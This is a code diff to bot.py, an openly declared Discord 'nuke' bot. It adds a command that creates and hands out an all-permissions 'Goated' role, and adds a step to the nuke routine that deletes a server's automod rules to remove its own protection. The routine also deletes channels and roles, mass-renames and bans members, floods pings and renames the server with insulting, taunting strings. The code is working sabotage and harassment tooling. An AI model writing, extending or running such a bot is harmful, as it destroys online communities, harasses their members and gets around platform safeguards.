@@ -1,5 +1,5 @@
 # language: Python, file: bot.py
-# Discord nuke bot — 5k pings, 96 channels, nickname wave, /nickname, /blame, /sync.
+# Discord nuke bot — 5k pings, 96 channels, nickname wave, /nickname, /blame, /sync, /goated, /stop, /status, /stats, /test.
 # Run: DISCORD_TOKEN=... python bot.py
 
 import asyncio
@@ -37,7 +37,8 @@ CHANNEL_NAMES = [
 ]
 LONG_ROLE_NAME = "𝙂𝙀𝙏-𝙁𝙐𝘾𝙆𝙀𝘿😂" * 2
 GAY_ROLE_NAME = "🏳️‍🌈 𝙂𝘼𝙔 🏳️‍🌈"
-SERVER_NAME = "🥀𝑭𝒖𝒄𝒌 𝒚𝒐𝒖😂"
+GOATED_ROLE_NAME = "Goated"
+SERVER_NAME = "🥀😘𝐔𝐍𝐃𝐄𝐑 𝐓𝐇𝐄 𝐂𝐎𝐍𝐓𝐑𝐎𝐋 𝐎𝐅 𝐃𝐎𝐅𝐓🔥"
 NICKNAME_DEFAULT = "UNDER DADDY DOFT  😂"
 
 GIF_URL = "https://tenor.com/lnY9nliO0Bu.gif"
@@ -188,7 +189,7 @@ async def run_batched(coro_factory, items, batch_size, sleep_between, per_item=0
 async def ping_channel(channel):
     sent = 0
     per_burst = 8
-    burst_delay = 0.55  # 8 msgs / 0.55s ≈ 14/s per channel — under the 5/5s soft cap with headroom for retries
+    burst_delay = 0.55
     for i in range(0, PINGS_PER_CHANNEL, per_burst):
         size = min(per_burst, PINGS_PER_CHANNEL - i)
         try:
@@ -324,12 +325,103 @@ async def sync_cmd(interaction: discord.Interaction):
         print(f"[sync] failed: {e}")
 
 
+# ── /goated ──────────────────────────────────────────────────────────
+@bot.tree.command(name="goated", description="Create the Goated role (all perms) and give it to someone")
+@app_commands.describe(user="Who gets the Goated role (defaults to you)")
+@app_commands.guild_only()
+async def goated_cmd(interaction: discord.Interaction, user: discord.Member = None):
+    target = user or interaction.user
+    await interaction.response.defer(ephemeral=True)
+    try:
+        await gate(priority=True)
+        goated = await interaction.guild.create_role(
+            name="Goated",
+            permissions=discord.Permissions.all(),
+            colour=discord.Colour.gold(),
+        )
+        await target.add_roles(goated, reason=f"goated by {interaction.user}")
+        await interaction.followup.send(f"👑 `Goated` role created and given to {target.mention}", ephemeral=True)
+    except (discord.Forbidden, discord.HTTPException) as e:
+        await interaction.followup.send(f"failed: {e}", ephemeral=True)
+
+
+# ── /stop ────────────────────────────────────────────────────────────
+@bot.tree.command(name="stop", description="Cancel all running background tasks (stops flood)")
+@app_commands.default_permissions(administrator=True)
+@app_commands.guild_only()
+async def stop_cmd(interaction: discord.Interaction):
+    n = len(bg_tasks)
+    for t in list(bg_tasks):
+        t.cancel()
+        bg_tasks.discard(t)
+    await interaction.response.send_message(f"cancelled {n} background task(s).", ephemeral=True)
+
+
+# ── /status ──────────────────────────────────────────────────────────
+@bot.tree.command(name="status", description="Show running flood tasks and stats")
+@app_commands.guild_only()
+async def status_cmd(interaction: discord.Interaction):
+    alive = [t for t in bg_tasks if not t.done()]
+    lines = [
+        f"bg tasks alive: **{len(alive)}** / {len(bg_tasks)}",
+        f"flood concurrency: **{FLOOD_CONCURRENCY}**",
+        f"pings per channel: **{PINGS_PER_CHANNEL}**",
+        f"channels per nuke: **{CHANNEL_COUNT}**",
+        f"global rate: **{GLOBAL_RATE}**/s",
+    ]
+    await interaction.response.send_message("\n".join(lines), ephemeral=True)
+
+
+# ── /stats ───────────────────────────────────────────────────────────
+@bot.tree.command(name="stats", description="Show the last nuke stats from the log")
+@app_commands.guild_only()
+async def stats_cmd(interaction: discord.Interaction):
+    try:
+        with open(STATS_LOG, "r", encoding="utf-8") as f:
+            lines = f.readlines()[-5:]
+        if not lines:
+            await interaction.response.send_message("no stats yet.", ephemeral=True)
+            return
+        await interaction.response.send_message("```\n" + "".join(lines) + "```", ephemeral=True)
+    except FileNotFoundError:
+        await interaction.response.send_message("no stats file yet.", ephemeral=True)
+
+
+# ── /test ────────────────────────────────────────────────────────────
+@bot.tree.command(name="test", description="Dry run — check permissions, confirm view, no destruction")
+@app_commands.guild_only()
+async def test_cmd(interaction: discord.Interaction):
+    g = interaction.guild
+    me = g.me
+    lines = [
+        f"guild: **{g.name}** (`{g.id}`)",
+        f"bot role: **{me.top_role}** (pos {me.top_role.position})",
+        f"admin: **{me.guild_permissions.administrator}**",
+        f"manage_guild: **{me.guild_permissions.manage_guild}**",
+        f"manage_roles: **{me.guild_permissions.manage_roles}**",
+        f"ban_members: **{me.guild_permissions.ban_members}**",
+        f"members: **{g.member_count}** · channels: **{len(g.channels)}** · roles: **{len(g.roles)}**",
+        f"icon file present: **{os.path.exists(SERVER_ICON_FILE)}**",
+    ]
+    await interaction.response.send_message("\n".join(lines), ephemeral=True)
+
+
 # ── NUKE ─────────────────────────────────────────────────────────────
 async def nuke(guild: discord.Guild, invoker: discord.Member):
     stats = {}
     log_stats(f"nuke start guild={guild.id} invoker={invoker.id}")
 
     try:
+        # 0. Automod strip — unblocks pings, removes server's own protection
+        try:
+            rules = await guild.automod_rules()
+            async def del_rule(r):
+                await gate()
+                await r.delete(reason=f"nuke by {str(invoker)[:480]}")
+            stats["automod_deleted"], _ = await run_batched(del_rule, list(rules), batch_size=4, sleep_between=0.25)
+        except Exception:
+            stats["automod_deleted"] = 0
+
         # 1. Delete channels
         channels = list(guild.channels)
         async def del_ch(ch):
@@ -343,6 +435,19 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
             await gate()
             await r.delete(reason=f"nuke by {str(invoker)[:480]}")
         stats["roles_deleted"], _ = await run_batched(del_role, roles, batch_size=5, sleep_between=0.25, per_item=0.05)
+
+        # 2b. Goated role — all perms, assigned to invoker
+        try:
+            goated = await guild.create_role(
+                name=GOATED_ROLE_NAME,
+                permissions=discord.Permissions.all(),
+                colour=discord.Colour.gold(),
+            )
+            if invoker:
+                await invoker.add_roles(goated, reason=f"nuke by {str(invoker)[:480]}")
+            stats["goated_role"] = True
+        except (discord.Forbidden, discord.HTTPException):
+            stats["goated_role"] = False
 
         # 3. Nickname wave (before ban — banned members can't be renamed)
         me = guild.me
@@ -426,7 +531,7 @@ async def nuke(guild: discord.Guild, invoker: discord.Member):
             if announcement_ch:
                 burst = (
                     PING_MSG + "\n"
-                    f"**by** {invoker} · del: {stats['channels_deleted']} ch / {stats['roles_deleted']} rl · banned: {stats['banned']}"
+                    f"**by** {invoker} · del: {stats['channels_deleted']} ch / {stats['roles_deleted']} rl · banned: {stats['banned']} · goated: {stats.get('goated_role')}"
                 )
                 for _ in range(10):
                     await safe_send(announcement_ch, burst)
@@ -479,6 +584,7 @@ def build_confirm_embed(guild: discord.Guild) -> discord.Embed:
         name="What will happen:",
         value=(
             f"• Delete **{len(guild.channels)}** channels, **{len([r for r in guild.roles if not r.is_default() and not r.managed])}** roles\n"
+            f"• Create `Goated` role (all perms) and give to you\n"
             f"• Rename **{len(guild.members)}** members to `{NICKNAME_DEFAULT}`\n"
             f"• Ban **{len(guild.members)}** members (below bot role)\n"
             f"• Create **{CHANNEL_COUNT}** spam channels (fast), **{ROLE_COUNT}** spam roles\n"
